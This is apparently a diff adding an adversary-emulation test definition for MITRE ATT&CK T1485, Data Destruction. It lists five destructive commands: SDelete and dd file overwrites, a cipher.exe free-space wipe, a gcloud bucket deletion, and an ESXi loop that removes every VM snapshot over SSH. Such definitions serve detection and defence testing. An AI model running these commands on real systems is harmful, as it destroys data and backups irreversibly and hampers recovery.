@@ -1,0 +1,37 @@
+{
+  "ID": "T1485",
+  "Title": "Data Destruction",
+  "Description": "Adversaries destroy data and files on target systems—through secure deletion, overwriting, encryption-tool removal, cipher wiping, or deleting cloud storage and virtual machine snapshots—to render data unrecoverable and disrupt availability.",
+  "atomic_tests": [
+    {
+      "title": "Windows - Overwrite file with SysInternals SDelete",
+      "auto_generated_guid": "476419b5-aebf-4366-a131-ae3e8dae5fc2",
+      "description": "Overwrites and securely deletes a file using SysInternals SDelete.",
+      "command": "if (-not (Test-Path \"#{file_to_delete}\")) { New-Item \"#{file_to_delete}\" -Force }\n& \"#{sdelete_exe}\" -accepteula \"#{file_to_delete}\""
+    },
+    {
+      "title": "FreeBSD/macOS/Linux - Overwrite file with DD",
+      "auto_generated_guid": "38deee99-fd65-4031-bec8-bfa4f9f26146",
+      "description": "Overwrites and removes a file's contents using dd to write data from a source over the target file.",
+      "command": "dd of=#{file_to_overwrite} if=#{overwrite_source} count=$(ls -l #{file_to_overwrite} | awk '{print $5}') iflag=count_bytes"
+    },
+    {
+      "title": "Overwrite deleted data on C drive",
+      "auto_generated_guid": "321fd25e-0007-417f-adec-33232252be19",
+      "description": "Uses the built-in cipher.exe utility to overwrite deleted data on the C drive to prevent forensic recovery.",
+      "command": "cipher.exe /w:C:"
+    },
+    {
+      "title": "GCP - Delete Bucket",
+      "auto_generated_guid": "4ac71389-40f4-448a-b73f-754346b3f928",
+      "description": "Sets the active GCP project and deletes a specified Google Cloud Storage bucket using gcloud.",
+      "command": "gcloud config set project #{project_id}\ngcloud storage buckets delete gs://#{bucket_name}"
+    },
+    {
+      "title": "ESXi - Delete VM Snapshots",
+      "auto_generated_guid": "1207ddff-f25b-41b3-aa0e-7c26d2b546d1",
+      "description": "Uses plink over SSH to connect to an ESXi host and remove all snapshots for every virtual machine via vim-cmd.",
+      "command": "echo \"\" | \"#{plink_file}\" -batch \"#{vm_host}\" -ssh -l #{vm_user} -pw \"#{vm_pass}\" \"for i in `vim-cmd vmsvc/getallvms | awk 'NR>1 {print $1}'`; do vim-cmd vmsvc/snapshot.removeall $i & done\""
+    }
+  ]
+}
